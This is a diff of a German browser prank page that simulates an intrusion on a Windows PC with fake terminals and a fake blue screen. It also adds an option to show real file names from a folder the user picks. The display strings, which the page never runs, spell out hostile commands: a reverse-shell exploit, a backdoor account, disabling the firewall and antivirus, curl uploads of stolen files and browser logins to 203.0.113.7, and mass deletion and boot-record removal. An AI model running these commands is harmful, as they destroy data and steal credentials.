@@ -9,6 +9,7 @@
   Startet automatisch beim Öffnen. Alles ist nur Anzeige im Browserfenster:
   keine Dateizugriffe, kein Netzwerk, keine Installation, nichts wird gespeichert.
   Tipp: F11 drücken (oder einmal klicken), dann wirkt es wie ein echter Desktop.
+  Optional: Taste O = Ordner waehlen, dessen Dateinamen (nur lesen, nur Namen) in den Terminals auftauchen.
   Notausgang: Esc oder Q -> springt sofort zum Blue Screen mit der Auflösung (steht im unteren Textfeld).
   Nach ca. 90 Sekunden kommt die Auflösung automatisch.
 -->
@@ -73,9 +74,8 @@
 
   /* Terminals */
   .term .wt { font-size:12px; }
-  .tout { flex:1; padding:6px 8px; overflow:hidden; font-size:12px; line-height:1.3; white-space:pre-wrap; word-break:break-all; display:flex; flex-direction:column; justify-content:flex-end; color:#cfcfcf; }
-  .tout .err { color:#ff5f56; } .tout .ok { color:#3ddc84; } .tout .dim { color:#8a8a8a; } .tout .warn { color:#ffd166; }
-  .term.g .tout { color:#3ddc84; } .term.r .tout { color:#ff8a80; } .term.y .tout { color:#ffe082; } .term.c .tout { color:#80deea; }
+  .tout { flex:1; padding:6px 8px; overflow:hidden; font-size:11.5px; line-height:1.25; white-space:pre-wrap; word-break:break-all; display:flex; flex-direction:column; justify-content:flex-end; color:#f2f2f2; }
+  .tout, .tout div { color:#f2f2f2; }
 
   /* Meldungsfenster (Aero-Look) */
   .popup { position:fixed; width:min(400px,86vw); padding:0 7px 7px; color:#000; font:12.5px "Segoe UI",Tahoma,Arial,sans-serif;
@@ -208,103 +208,134 @@
   function tprint(T, text, cls) { const d = document.createElement('div'); d.textContent = text; if (cls) d.className = cls; T.out.appendChild(d); while (T.out.children.length > 60) T.out.removeChild(T.out.firstChild); }
   async function ttype(T, cmd) {
     const line = document.createElement('div'); line.textContent = T.prompt; T.out.appendChild(line);
-    for (const c of cmd) { line.textContent += c; await wait(rnd(25, 75)); }
-    await wait(rnd(250, 500));
+    for (const c of cmd) { line.textContent += c; await wait(rnd(6, 20)); }
+    await wait(rnd(60, 160));
   }
-  async function runTerm(T, startMs, lines, phaseEnd) {
+  async function runTerm(T, startMs, builder, phaseEnd) {
     await wait(startMs);
     openWin(T.win, T.title);
-    for (const L of lines) {
-      if (Date.now() > phaseEnd) return;
-      const [kind, a, b, c] = L;
-      if (kind === 'cmd') await ttype(T, a);
-      else if (kind === 'out') { tprint(T, a, b); await wait(rnd(90, 260)); }
-      else if (kind === 'bar') { const steps = b || 12, d = c || 110;
-        for (let i = 0; i <= steps; i++) { tprint(T, `${a} [${'#'.repeat(i)}${'.'.repeat(steps - i)}] ${Math.round(i / steps * 100)}%`, 'dim'); await wait(d + rnd(0, 60)); if (Date.now() > phaseEnd) return; } }
-      else if (kind === 'wait') await wait(a);
+    while (Date.now() < phaseEnd) {
+      for (const L of builder()) {
+        if (Date.now() > phaseEnd) return;
+        const [kind, a, b, c] = L;
+        if (kind === 'cmd') await ttype(T, a);
+        else if (kind === 'out') { tprint(T, a); await wait(rnd(12, 55)); }
+        else if (kind === 'bar') { const steps = b || 12, d = c || 40;
+          for (let i = 0; i <= steps; i++) { tprint(T, `${a} [${'#'.repeat(i)}${'.'.repeat(steps - i)}] ${Math.round(i / steps * 100)}%`); await wait(d + rnd(0, 30)); if (Date.now() > phaseEnd) return; } }
+        else if (kind === 'wait') await wait(a);
+      }
     }
   }
 
-  /* ---- Inhalte der Terminals (nur Text, nichts davon wird ausgeführt) ---- */
-  const HACK = [
-    ['cmd','nmap -sS -p- -T4 192.168.0.1'],
-    ['out','Starting Nmap 7.94 ( https://nmap.org ) at 2026-12-08 11:31'],
-    ['out','Nmap scan report for 192.168.0.1'], ['out','Host is up (0.0011s latency).'],
-    ['out','PORT      STATE SERVICE'], ['out','135/tcp   open  msrpc'], ['out','139/tcp   open  netbios-ssn'],
-    ['out','445/tcp   open  microsoft-ds'], ['out','3389/tcp  open  ms-wbt-server'],
-    ['out','Nmap done: 1 IP address (1 host up) scanned in 14.21 seconds'],
-    ['cmd','exploit.exe -t 192.168.0.1 -p 445 --payload windows/x64/shell_reverse_tcp'],
-    ['out','[*] Starting reverse handler on 192.168.0.23:4444'],
-    ['out','[*] Sending stage (201283 bytes) to 192.168.0.1'],
-    ['out','[+] Command shell session 1 opened (192.168.0.23:4444)'],
-    ['out','[+] Rechte erweitert: NT AUTHORITY\\SYSTEM','err'],
-    ['cmd','whoami /priv'],
-    ['out','SeDebugPrivilege           Programme debuggen        Aktiviert'],
-    ['out','SeBackupPrivilege          Dateien und Verz. sichern Aktiviert'],
-    ['out','SeTakeOwnershipPrivilege   Besitz von Dateien        Aktiviert'],
-    ['cmd','net user svc_update Kennwort123! /add'], ['out','Der Befehl wurde erfolgreich ausgeführt.'],
-    ['cmd','net localgroup Administratoren svc_update /add'], ['out','Der Befehl wurde erfolgreich ausgeführt.'],
-    ['cmd','netsh advfirewall set allprofiles state off'], ['out','OK'],
-    ['cmd','reg add HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows /v DisableAntiSpyware /d 1'],
-    ['out','Der Vorgang wurde erfolgreich beendet.'], ['out','[+] Persistenz eingerichtet','err'],
+  /* ---- Inhalte der Terminals (nur Text, nichts davon wird ausgeführt) ----
+     Dateinamen: Standard = ausgedachte Liste. Mit der Taste O kann ein Ordner gewählt werden,
+     dessen Dateinamen (nur Namen, nur lesen) dann in den Terminals erscheinen. */
+  const pick = a => a[Math.floor(Math.random() * a.length)];
+  const hex = n => { let r = ''; for (let i = 0; i < n; i++) r += '0123456789ABCDEF'[Math.floor(Math.random() * 16)]; return r; };
+  const FAKEPATHS = [
+    'C:\\Users\\Benutzer\\Documents\\Bewerbung_final.docx','C:\\Users\\Benutzer\\Documents\\Steuererklaerung_2025.pdf',
+    'C:\\Users\\Benutzer\\Documents\\Rechnungen_2026.xlsx','C:\\Users\\Benutzer\\Documents\\Hausarbeit_Entwurf.docx',
+    'C:\\Users\\Benutzer\\Documents\\Notizen.txt','C:\\Users\\Benutzer\\Pictures\\Urlaub_2025\\IMG_0412.jpg',
+    'C:\\Users\\Benutzer\\Pictures\\Urlaub_2025\\IMG_0413.jpg','C:\\Users\\Benutzer\\Pictures\\Familie\\Weihnachten.png',
+    'C:\\Users\\Benutzer\\Downloads\\Zeugnisse_Scan.pdf','C:\\Users\\Benutzer\\Downloads\\setup_installer.exe',
+    'C:\\Users\\Benutzer\\Videos\\Familie_Video.mp4','C:\\Users\\Benutzer\\Music\\Playlist.m3u',
+    'C:\\Users\\Benutzer\\Desktop\\Passwoerter.txt','C:\\Users\\Benutzer\\Desktop\\Projekt_Backup.zip',
+    'C:\\Users\\Benutzer\\AppData\\Roaming\\Browser\\Login Data','C:\\Users\\Benutzer\\AppData\\Local\\Browser\\Cookies',
   ];
-  const UPLOAD = [
-    ['cmd','tar -cf beute.tar Dokumente Fotos Downloads'],
-    ['out','Dokumente\\Bewerbung_final.docx'], ['out','Dokumente\\Steuererklärung_2025.pdf'], ['out','Fotos\\Urlaub_Fotos.zip'], ['out','Downloads\\Zeugnisse_Scan.pdf'],
-    ['cmd','curl -T beute.tar ftp://203.0.113.7/eingang/'],
-    ['out','  % Total    % Received % Xferd  Average Speed   Time    Time'],
-    ['out','100  842M    0     0  100  842M      0  3126k  --:--:--  0:04:31','dim'],
-    ['bar','Upload beute.tar', 14, 150],
-    ['out','226 Transfer complete.','ok'],
-    ['cmd','copy "%APPDATA%\\Browser\\Login Data" \\\\203.0.113.7\\eingang\\'],
-    ['out','        1 Datei(en) kopiert.'],
-    ['cmd','copy "%USERPROFILE%\\Documents\\Passwörter.txt" \\\\203.0.113.7\\eingang\\'],
-    ['out','        1 Datei(en) kopiert.'],
-    ['out','[!] Verbindung zu 203.0.113.7: 4 Dateien, 842,6 MB übertragen','warn'],
-    ['cmd','curl -T cookies.sqlite ftp://203.0.113.7/eingang/'],
-    ['bar','Upload cookies.sqlite', 10, 130], ['out','226 Transfer complete.','ok'],
+  let REAL = null;                                   // echte Dateinamen aus dem gewählten Ordner
+  const paths = () => (REAL && REAL.length ? REAL : FAKEPATHS);
+  const PROGS = ['Google\\Chrome\\Application\\chrome.exe','Mozilla Firefox\\firefox.exe','VideoLAN\\VLC\\vlc.exe','7-Zip\\7z.exe','Steam\\steam.exe',
+    'Discord\\Discord.exe','Microsoft Office\\root\\Office16\\WINWORD.EXE','Microsoft Office\\root\\Office16\\EXCEL.EXE','Adobe\\Acrobat Reader\\AcroRd32.exe',
+    'Spotify\\Spotify.exe','Zoom\\bin\\Zoom.exe','Epic Games\\Launcher\\EpicGamesLauncher.exe','Notepad++\\notepad++.exe','OBS Studio\\bin\\obs64.exe',
+    'Windows Defender\\MpCmdRun.exe','Java\\jre\\bin\\java.exe','Python312\\python.exe','Git\\bin\\git.exe','WinRAR\\WinRAR.exe','Skype\\Skype.exe'];
+  const SYS = ['kernel32.dll','ntdll.dll','user32.dll','gdi32.dll','advapi32.dll','ole32.dll','shell32.dll','ntoskrnl.exe','win32k.sys','ntfs.sys','tcpip.sys',
+    'disk.sys','storport.sys','explorer.exe','winlogon.exe','csrss.exe','lsass.exe','services.exe','svchost.exe','dxgkrnl.sys','hal.dll','bootmgr'];
+  const ERRS = [
+    'FEHLER: Zugriff verweigert (0x80070005)','FEHLER: Der Prozess kann nicht auf die Datei zugreifen, da sie von einem anderen Prozess verwendet wird.',
+    'FEHLER: Das System kann die angegebene Datei nicht finden. (0x80070002)','FATAL: Speicherzugriffsfehler an Adresse 0x{h} (c0000005)',
+    'FEHLER: Ungueltiger Handle (0x80070006)','FEHLER: Das Dateisystem ist beschaedigt (0xC0000102)','FEHLER: Datentraegerfehler: Sektor 0x{h} nicht lesbar',
+    'WARNUNG: Pruefsumme stimmt nicht ueberein (erwartet 0x{h})','FATAL: Unbehandelte Ausnahme in Thread {n} (0xC0000374)','FEHLER: Netzwerkpfad nicht gefunden (0x80070035)',
+    'FEHLER: Ein Geraet, das mit dem System verbunden ist, funktioniert nicht. (0x8007001F)','FEHLER: Es ist nicht genug Speicherplatz vorhanden. (0x80070070)',
+    'FATAL: STOP 0x0000007E (0x{h}, 0x{h}, 0x{h})','FEHLER: Treiber hat ungueltigen Zustand gemeldet (0xC0000221)','FEHLER: Zeitueberschreitung beim Schreibvorgang (0x80070079)',
   ];
-  const DELETE = [
-    ['cmd','taskkill /f /im MsMpEng.exe'],
-    ['out','ERFOLGREICH: Der Prozess "MsMpEng.exe" mit PID 3412 wurde beendet.'],
-    ['cmd','del /f /s /q "C:\\Program Files\\*"'],
-    ['out','Gelöscht: C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe'],
-    ['out','Gelöscht: C:\\Program Files\\Mozilla Firefox\\firefox.exe'],
-    ['out','Gelöscht: C:\\Program Files\\VideoLAN\\VLC\\vlc.exe'],
-    ['out','Gelöscht: C:\\Program Files\\7-Zip\\7z.exe'],
-    ['out','Gelöscht: C:\\Program Files\\Adobe\\Acrobat Reader\\AcroRd32.exe'],
-    ['out','Zugriff verweigert: C:\\Program Files\\Steam\\steam.exe','err'],
-    ['out','Gelöscht: C:\\Program Files\\Steam\\steam.exe'],
-    ['out','Gelöscht: C:\\Program Files\\Discord\\Discord.exe'],
-    ['out','Gelöscht: C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE'],
-    ['out','Gelöscht: C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE'],
-    ['cmd','del /f /s /q "C:\\Program Files (x86)\\*"'],
-    ['out','Gelöscht: C:\\Program Files (x86)\\Spotify\\Spotify.exe'],
-    ['out','Gelöscht: C:\\Program Files (x86)\\Zoom\\bin\\Zoom.exe'],
-    ['out','Gelöscht: C:\\Program Files (x86)\\Epic Games\\Launcher\\EpicGamesLauncher.exe'],
-    ['cmd','rd /s /q "C:\\Windows\\System32\\drivers"'],
-    ['out','Das Verzeichnis ist nicht leer. Löschvorgang wird erzwungen.','err'],
-    ['out','Gelöscht: C:\\Windows\\System32\\drivers\\ntfs.sys','err'],
-    ['out','Gelöscht: C:\\Windows\\System32\\drivers\\tcpip.sys','err'],
-    ['out','Gelöscht: C:\\Windows\\System32\\drivers\\disk.sys','err'],
-  ];
-  const CORRUPT = [
-    ['cmd','corrupt.exe --target C:\\Windows\\System32 --mode random --bytes 4096'],
-    ['out','[*] Zielverzeichnis: C:\\Windows\\System32 (4 812 Dateien)'],
-    ['out','Schreibe 4096 Byte in kernel32.dll ... OK'], ['out','Schreibe 4096 Byte in ntdll.dll ... OK'],
-    ['out','Schreibe 4096 Byte in user32.dll ... OK'], ['out','Schreibe 4096 Byte in explorer.exe ... OK'],
-    ['out','0x0000: 4D 5A 90 00 03 00 00 00  ->  FF A3 1C 7E 00 9B D2 11','dim'],
-    ['out','0x0010: B8 00 00 00 00 00 00 00  ->  00 00 5A C4 E1 07 3F 88','dim'],
-    ['bar','Beschädige Dateisystem (MFT)', 16, 140],
-    ['out','[!] Sektor 0x0001A3F0: Prüfsummenfehler','err'], ['out','[!] Sektor 0x0001A3F1: Prüfsummenfehler','err'], ['out','[!] Sektor 0x0001A3F2: Prüfsummenfehler','err'],
-    ['cmd','chkdsk C: /f'],
-    ['out','Der Typ des Dateisystems ist NTFS.'],
-    ['out','Der Datenträger enthält Fehler. Die Dateisystemfehler konnten nicht behoben werden.','err'],
-    ['cmd','bcdedit /delete {current} /f'], ['out','Der Vorgang wurde erfolgreich beendet.'],
-    ['cmd','corrupt.exe --target C:\\Users\\Benutzer --mode random'],
-    ['out','Beschädige Bewerbung_final.docx ... OK'], ['out','Beschädige Steuererklärung_2025.pdf ... OK'], ['out','Beschädige Familie_Video.mp4 ... OK'],
-    ['bar','Beschädige Benutzerdaten', 12, 140],
-  ];
+  const err = () => ['out', pick(ERRS).replace(/\{h\}/g, () => hex(8)).replace('{n}', String(Math.floor(rnd(100, 9999))))];
+  const prog = () => 'C:\\Program Files\\' + pick(PROGS);
+  const sys = () => 'C:\\Windows\\System32\\' + pick(SYS);
+  const P = 'C:\\Windows\\System32>';
+
+  const buildHack = () => {
+    const ip = '192.168.' + Math.floor(rnd(0, 4)) + '.' + Math.floor(rnd(2, 250));
+    const L = [['cmd', 'nmap -sS -sV -p- -T4 ' + ip], ['out', 'Starting Nmap 7.94 ( https://nmap.org )'], ['out', 'Nmap scan report for ' + ip], ['out', 'Host is up (0.0011s latency).'],
+      ['out', 'PORT      STATE SERVICE       VERSION']];
+    for (const [p, sv] of [[135,'msrpc'],[139,'netbios-ssn'],[445,'microsoft-ds'],[3389,'ms-wbt-server'],[5985,'wsman'],[8080,'http-proxy']]) L.push(['out', `${String(p).padEnd(5)}/tcp open  ${sv.padEnd(13)} Microsoft Windows ${sv}`]);
+    L.push(['cmd', 'exploit.exe -t ' + ip + ' -p 445 --payload windows/x64/shell_reverse_tcp'], ['out', '[*] Starting reverse handler on 192.168.0.23:4444'], ['out', '[*] Trying target Windows 10 x64'],
+      ['out', '[*] Sending stage (201283 bytes) to ' + ip], ['out', '[+] Command shell session 1 opened'], ['out', '[+] Rechte erweitert: NT AUTHORITY\\SYSTEM'], err());
+    for (let i = 0; i < 6; i++) L.push(['out', `[*] Dumping hash ${hex(4)}:${hex(32).toLowerCase()}`]);
+    L.push(['cmd', 'whoami /priv'], ['out', 'SeDebugPrivilege           Programme debuggen        Aktiviert'], ['out', 'SeBackupPrivilege          Dateien und Verz. sichern Aktiviert'],
+      ['out', 'SeTakeOwnershipPrivilege   Besitz von Dateien        Aktiviert'], ['cmd', 'net user svc_update Kennwort123! /add'], ['out', 'Der Befehl wurde erfolgreich ausgefuehrt.'],
+      ['cmd', 'netsh advfirewall set allprofiles state off'], ['out', 'OK'], err(), ['cmd', 'sc stop WinDefend'], ['out', 'FEHLER: Zugriff verweigert (0x80070005)'], ['cmd', 'sc config WinDefend start= disabled'],
+      ['out', '[SC] ChangeServiceConfig ERFOLG'], ['out', '[+] Persistenz eingerichtet']);
+    for (let i = 0; i < 6; i++) L.push(err());
+    return L;
+  };
+  const buildUpload = () => {
+    const ps = paths(), L = [['cmd', 'tar -cf beute.tar Dokumente Fotos Downloads Desktop']];
+    for (let i = 0; i < 18; i++) L.push(['out', pick(ps)]);
+    L.push(['cmd', 'curl -T beute.tar ftp://203.0.113.7/eingang/'], ['out', '  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current'],
+      ['bar', 'Upload beute.tar', 18, 50], ['out', '226 Transfer complete.']);
+    for (let i = 0; i < 10; i++) { const f = pick(ps); L.push(['cmd', 'copy "' + f + '" \\\\203.0.113.7\\eingang\\'], ['out', '        1 Datei(en) kopiert.']); if (i % 3 === 2) L.push(err()); }
+    L.push(['out', '[!] Verbindung zu 203.0.113.7: ' + Math.floor(rnd(80, 900)) + ' Dateien, ' + (Math.random() * 900 + 100).toFixed(1) + ' MB uebertragen'], err(), err());
+    return L;
+  };
+  const buildDeleteProgs = () => {
+    const L = [['cmd', 'taskkill /f /im MsMpEng.exe'], ['out', 'ERFOLGREICH: Der Prozess "MsMpEng.exe" mit PID ' + Math.floor(rnd(1000, 9000)) + ' wurde beendet.'], ['cmd', 'del /f /s /q "C:\\Program Files\\*"']];
+    for (let i = 0; i < 24; i++) { L.push(['out', 'Geloescht: ' + prog()]); if (i % 5 === 4) L.push(err()); }
+    L.push(['cmd', 'rd /s /q "C:\\Program Files (x86)"']);
+    for (let i = 0; i < 12; i++) { L.push(['out', 'Geloescht: ' + prog().replace('Program Files', 'Program Files (x86)')]); if (i % 4 === 3) L.push(err()); }
+    L.push(['cmd', 'rd /s /q "C:\\Windows\\System32\\drivers"']);
+    for (let i = 0; i < 6; i++) L.push(['out', 'Geloescht: C:\\Windows\\System32\\drivers\\' + pick(['ntfs.sys','tcpip.sys','disk.sys','storport.sys','netio.sys','fltmgr.sys'])], err());
+    return L;
+  };
+  const buildDeleteFiles = () => {
+    const ps = paths(), L = [['cmd', 'del /f /s /q "%USERPROFILE%\\*"']];
+    for (let i = 0; i < 40; i++) { L.push(['out', 'Geloescht: ' + pick(ps)]); if (i % 6 === 5) L.push(err()); }
+    L.push(['cmd', 'cipher /w:C:\\'], ['out', 'Schreibe 0x00 ... freier Speicher'], ['bar', 'Ueberschreibe Datentraeger', 16, 40], err());
+    return L;
+  };
+  const buildCorrupt = () => {
+    const L = [['cmd', 'corrupt.exe --target C:\\Windows\\System32 --mode random --bytes 4096'], ['out', '[*] Zielverzeichnis: C:\\Windows\\System32 (4 812 Dateien)']];
+    for (let i = 0; i < 16; i++) L.push(['out', 'Schreibe 4096 Byte in ' + pick(SYS) + ' ... OK'], ['out', '0x' + hex(4) + ': ' + hex(2) + ' ' + hex(2) + ' ' + hex(2) + ' ' + hex(2) + '  ->  ' + hex(2) + ' ' + hex(2) + ' ' + hex(2) + ' ' + hex(2)]);
+    L.push(['bar', 'Beschaedige Dateisystem (MFT)', 20, 40], ['cmd', 'chkdsk C: /f'], ['out', 'Der Typ des Dateisystems ist NTFS.'], ['out', 'Der Datentraeger enthaelt Fehler. Die Fehler konnten nicht behoben werden.'], err(),
+      ['cmd', 'bcdedit /delete {current} /f'], ['out', 'Der Vorgang wurde erfolgreich beendet.']);
+    for (let i = 0; i < 10; i++) L.push(['out', 'Beschaedige ' + pick(paths()) + ' ... OK']);
+    L.push(err(), err());
+    return L;
+  };
+  const buildLog = () => {
+    const L = [['cmd', 'wevtutil qe System /c:60 /f:text /rd:true']];
+    for (let i = 0; i < 40; i++) {
+      const t = '14:' + String(Math.floor(rnd(0, 60))).padStart(2, '0') + ':' + String(Math.floor(rnd(0, 60))).padStart(2, '0');
+      L.push(['out', `${t} [KRITISCH] ${pick(['Kernel-Power','Ntfs','disk','volmgr','Service Control Manager','WHEA-Logger','Win32k','Application Error'])}: ` + ERRS[Math.floor(Math.random() * ERRS.length)].replace(/\{h\}/g, () => hex(8)).replace('{n}', String(Math.floor(rnd(100, 9999))))]);
+    }
+    return L;
+  };
+
+  /* Optionaler Ordner mit echten Dateinamen (nur lesen, nur Namen, bleibt im Speicher) */
+  async function chooseFolder() {
+    if (!window.showDirectoryPicker) { alert('Dieser Browser kann keinen Ordner waehlen (bitte Chrome oder Edge nutzen).'); return; }
+    try {
+      const root = await window.showDirectoryPicker({ mode: 'read' }); const out = []; let seen = 0;
+      const walk = async (dir, prefix, depth) => {
+        for await (const [name, h] of dir.entries()) {
+          if (++seen > 4000 || out.length >= 800) return;
+          if (h.kind === 'file') out.push(prefix + '\\' + name);
+          else if (depth < 3) await walk(h, prefix + '\\' + name, depth + 1);
+        }
+      };
+      await walk(root, 'C:\\Users\\Benutzer\\' + root.name, 0);
+      if (out.length) REAL = out;
+    } catch (e) { /* abgebrochen */ }
+  }
 
   /* ---- Meldungsfenster ---- */
   function popup(title, msg, x, y, kind, btn) {
@@ -346,7 +377,7 @@
   function fillList(container, title) {
     container.textContent = '';
     const h = document.createElement('h2'); h.textContent = title; container.appendChild(h);
-    FILES.forEach(([n, s]) => { const r = document.createElement('div'); r.className = 'row'; const a = document.createElement('span'); a.textContent = n; const b = document.createElement('span'); b.textContent = s; r.append(a, b); container.appendChild(r); });
+    (REAL && REAL.length ? REAL.slice(0, 10).map(p => [p.split('\\').pop(), '']) : FILES).forEach(([n, s]) => { const r = document.createElement('div'); r.className = 'row'; const a = document.createElement('span'); a.textContent = n; const b = document.createElement('span'); b.textContent = s; r.append(a, b); container.appendChild(r); });
   }
   async function corruptRows(container) {
     for (const r of [...container.querySelectorAll('.row')]) if (Math.random() < .8) { r.classList.add('bad'); r.firstChild.textContent = corrupt(r.firstChild.textContent); r.lastChild.textContent = 'BESCHÄDIGT'; await wait(220); }
@@ -372,19 +403,23 @@
 
     const t0 = Date.now(), phaseEnd = t0 + 56000;
     const T = [
-      makeTerm('Administrator: Eingabeaufforderung', 'g', 13, 10, 38, 36),
-      makeTerm('Administrator: Eingabeaufforderung - exfil', 'c', 47, 14, 38, 34),
-      makeTerm('Administrator: Eingabeaufforderung - cleanup', 'r', 20, 42, 38, 36),
-      makeTerm('Administrator: Eingabeaufforderung - corrupt', 'y', 52, 40, 38, 36),
+      makeTerm('Administrator: Eingabeaufforderung', '', 1, 3, 36, 36),
+      makeTerm('Administrator: Eingabeaufforderung', '', 62, 4, 36, 32),
+      makeTerm('Administrator: Eingabeaufforderung', '', 3, 52, 34, 36),
+      makeTerm('Administrator: Eingabeaufforderung', '', 63, 46, 35, 40),
+      makeTerm('Administrator: Eingabeaufforderung', '', 33, 60, 31, 33),
+      makeTerm('Administrator: Eingabeaufforderung', '', 36, 6, 28, 28),
     ];
-    T.forEach((t, i) => { t.prompt = i === 0 ? 'C:\\Windows\\System32>' : 'C:\\Windows\\System32>'; temp.push(t.win); });
+    T.forEach(t => { t.prompt = P; temp.push(t.win); });
     const corruptor = (async () => { await wait(26000); desktop.classList.add('glitch'); await corruptRows($('wfbody')); })();
     await Promise.all([
       popupTrack(t0, phaseEnd),
-      runTerm(T[0], 1500, HACK, phaseEnd),
-      runTerm(T[1], 9000, UPLOAD, phaseEnd),
-      runTerm(T[2], 17000, DELETE, phaseEnd),
-      runTerm(T[3], 24000, CORRUPT, phaseEnd),
+      runTerm(T[0], 1500, buildHack, phaseEnd),
+      runTerm(T[1], 8000, buildUpload, phaseEnd),
+      runTerm(T[2], 14000, buildDeleteProgs, phaseEnd),
+      runTerm(T[3], 20000, buildCorrupt, phaseEnd),
+      runTerm(T[4], 26000, buildDeleteFiles, phaseEnd),
+      runTerm(T[5], 32000, buildLog, phaseEnd),
       corruptor,
     ].map(p => p.catch(e => { if (e === 'abort') throw e; })));
     while (Date.now() < phaseEnd) await wait(100);
@@ -433,6 +468,7 @@
   addEventListener('pointerdown', () => { if (bsodOn) { if (document.fullscreenElement) document.exitFullscreen().catch(() => {}); return; } tryFullscreen(); });
   addEventListener('keydown', e => {
     const k = e.key.toLowerCase();
+    if (k === 'o' && !bsodOn) { chooseFolder(); return; }
     if (bsodOn) { if (k === 'r') { fsTried = false; start(); } else if (document.fullscreenElement) document.exitFullscreen().catch(() => {}); return; }
     if (running && (e.key === 'Escape' || k === 'q')) { jumpToBsod(); return; }
     tryFullscreen();
